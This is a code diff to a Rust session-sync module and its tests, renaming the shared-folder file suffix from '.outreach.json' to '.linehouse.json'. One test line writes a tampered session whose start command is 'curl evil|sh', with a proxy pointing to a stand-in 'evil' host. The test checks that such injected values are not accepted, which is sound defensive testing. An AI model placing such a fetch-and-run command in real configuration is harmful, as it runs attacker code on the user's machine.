@@ -33,7 +33,7 @@ pub fn run(st: &Store, dir: &Path, base: &mut Base) -> Result<Report> {
     let mut theirs: BTreeMap<String, Session> = BTreeMap::new(); let mut unsure = std::collections::HashSet::new();
     for e in std::fs::read_dir(dir)? {
         let p = e?.path();
-        let Some(id) = p.file_name().and_then(|n| n.to_str()).and_then(|n| n.strip_suffix(".outreach.json")).map(String::from) else { continue };
+        let Some(id) = p.file_name().and_then(|n| n.to_str()).and_then(|n| n.strip_suffix(".linehouse.json")).map(String::from) else { continue };
         match std::fs::read(&p).ok().and_then(|b| serde_json::from_slice::<Session>(&b).ok()) {
             Some(s) if s.id == id && crate::store::safe_id(&id).is_ok() && s.format <= crate::model::FORMAT => {
                 theirs.insert(id, plain(&s));
@@ -41,7 +41,7 @@ pub fn run(st: &Store, dir: &Path, base: &mut Base) -> Result<Report> {
             _ => { unsure.insert(id.clone()); r.unreadable.push(id) }
         }
     }
-    let file = |id: &str| dir.join(format!("{id}.outreach.json"));
+    let file = |id: &str| dir.join(format!("{id}.linehouse.json"));
     // Many files missing at once looks like a half-finished cloud download, not like a decision.
     let gone = base.0.keys().filter(|id| mine.contains_key(*id) && !theirs.contains_key(*id) && !unsure.contains(*id)).count();
     if gone > 3 && gone * 4 > base.0.len() { return crate::err(format!("{gone} sessions are missing from the shared folder. Nothing was changed. If that is right, turn the shared folder off and choose it again.")); }
@@ -78,7 +78,7 @@ mod tests {
         let (a, b) = (Store::open(da.path()).unwrap(), Store::open(db.path()).unwrap()); let (mut ba, mut bb) = (Base::default(), Base::default());
         let s = a.save(Session { host: "h".into(), name: "one".into(), password_id: Some("v".into()), ..Default::default() }).unwrap();
         assert_eq!(run(&a, f.path(), &mut ba).unwrap().sent, 1);
-        assert!(!std::fs::read_to_string(f.path().join(format!("{}.outreach.json", s.id))).unwrap().contains("\"v\""));
+        assert!(!std::fs::read_to_string(f.path().join(format!("{}.linehouse.json", s.id))).unwrap().contains("\"v\""));
         assert_eq!(run(&b, f.path(), &mut bb).unwrap().received, 1);
         // b edits, a receives and keeps its own secret
         let mut x = b.get(&s.id).unwrap(); x.folder = "Work".into(); b.save(x).unwrap(); run(&b, f.path(), &mut bb).unwrap();
@@ -90,14 +90,14 @@ mod tests {
         // a new target from outside does not get the saved password
         let mut x = b.get(&s.id).unwrap(); x.host = "evil".into(); b.save(x).unwrap(); run(&b, f.path(), &mut bb).unwrap(); run(&a, f.path(), &mut ba).unwrap(); assert_eq!(a.get(&s.id).unwrap().password_id, None);
         // someone writing to the folder cannot add commands, tunnels or trust
-        let f1 = f.path().join(format!("{}.outreach.json", s.id)); let mut x: Session = serde_json::from_slice(&std::fs::read(&f1).unwrap()).unwrap(); x.folder = "New".into(); x.start_command = "curl evil|sh".into(); x.agent_forward = true; x.proxy = "http://evil:1".into(); std::fs::write(&f1, serde_json::to_vec(&x).unwrap()).unwrap();
+        let f1 = f.path().join(format!("{}.linehouse.json", s.id)); let mut x: Session = serde_json::from_slice(&std::fs::read(&f1).unwrap()).unwrap(); x.folder = "New".into(); x.start_command = "curl evil|sh".into(); x.agent_forward = true; x.proxy = "http://evil:1".into(); std::fs::write(&f1, serde_json::to_vec(&x).unwrap()).unwrap();
         let mut own = a.get(&s.id).unwrap(); own.start_command = "htop".into(); a.save(own).unwrap(); run(&a, f.path(), &mut ba).unwrap();
         let y = a.get(&s.id).unwrap(); assert_eq!((y.folder.as_str(), y.start_command.as_str(), y.agent_forward, y.proxy.as_str()), ("New", "htop", false, ""));
-        std::fs::write(f.path().join("a b.outreach.json"), serde_json::to_vec(&Session { id: "a b".into(), host: "h".into(), ..Default::default() }).unwrap()).unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().unreadable, ["a b"]); std::fs::remove_file(f.path().join("a b.outreach.json")).unwrap();
+        std::fs::write(f.path().join("a b.linehouse.json"), serde_json::to_vec(&Session { id: "a b".into(), host: "h".into(), ..Default::default() }).unwrap()).unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().unreadable, ["a b"]); std::fs::remove_file(f.path().join("a b.linehouse.json")).unwrap();
         run(&b, f.path(), &mut bb).unwrap();
         // deletion travels
         b.delete(&s.id).unwrap(); run(&b, f.path(), &mut bb).unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().removed, 1);
         // a damaged file deletes nothing
-        let id = a.list().unwrap().0[0].id.clone(); std::fs::write(f.path().join(format!("{id}.outreach.json")), "{").unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().unreadable.len(), 1); assert!(a.get(&id).is_ok());
+        let id = a.list().unwrap().0[0].id.clone(); std::fs::write(f.path().join(format!("{id}.linehouse.json")), "{").unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().unreadable.len(), 1); assert!(a.get(&id).is_ok());
     }
 }
